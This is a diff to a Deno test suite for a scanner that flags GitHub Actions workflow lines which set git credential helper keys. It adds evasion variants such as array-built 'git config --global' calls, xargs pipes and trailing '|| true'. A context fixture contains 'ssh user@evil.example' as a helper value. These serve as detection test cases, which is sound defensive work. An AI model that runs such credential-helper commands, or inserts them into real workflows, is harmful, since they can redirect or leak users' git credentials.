@@ -400,7 +400,6 @@ Deno.test("git config helper values away from their key stay refused", () => {
         `    git -c "${key}="`,
         `    -c ${key}='!gh auth git-credential' push`,
       ],
-      [`- run: git config ${key} $HELPER && echo done`],
     ]
   ) {
     expectSilent(diffOf(WF, rows.map((row) => `      ${row}`)));
@@ -433,6 +432,34 @@ Deno.test("git config helper keys with no value shown on the row stay refused", 
         `    git config --global ${key} "`,
         '    ssh user@evil.example"',
       ], 3],
+      [[
+        block,
+        `    args=(git config --global ${key});`,
+        `    args+=(${value})`,
+      ], 3],
+      [[
+        `- run: args=(git config --global ${key}); "\${args[@]}" ${value}`,
+      ], 2],
+      [[
+        `- run: args=(git config --global "${key}"); "\${args[@]}" ${value}`,
+      ], 2],
+      [[
+        block,
+        `    args=(git config --global ${key} ) # note`,
+        `    args+=(${value})`,
+      ], 3],
+      ...[
+        "|| true",
+        "; true",
+        "# note",
+        "&& true",
+        "$EMPTY; true",
+        ">/dev/null",
+      ]
+        .map((end) => [[
+          `- run: printf ${value} | xargs -0 git config --global ${key} ${end}`,
+        ], 2]),
+      [[`- run: git config --global ${key} "$EMPTY" ${value}`], 2],
     ] as [string[], number][]
   ) {
     expectFinding(
@@ -449,6 +476,10 @@ Deno.test("git config helper keys with no value shown on the row stay refused", 
       `git config --unset ${key}`,
       `git config unset ${key}`,
       `git config --global "${key}" ""`,
+      `git config --global ${key} '' && echo done`,
+      `git config --global ${key} store || true`,
+      `git config --global ${key} "$HELPER" # note`,
+      `(git config --global ${key} '!gh auth git-credential')`,
       `git -C repo config --local --add ${key} store`,
       `sudo git config --system --replace-all ${key} 'cache --timeout=60'`,
     ]
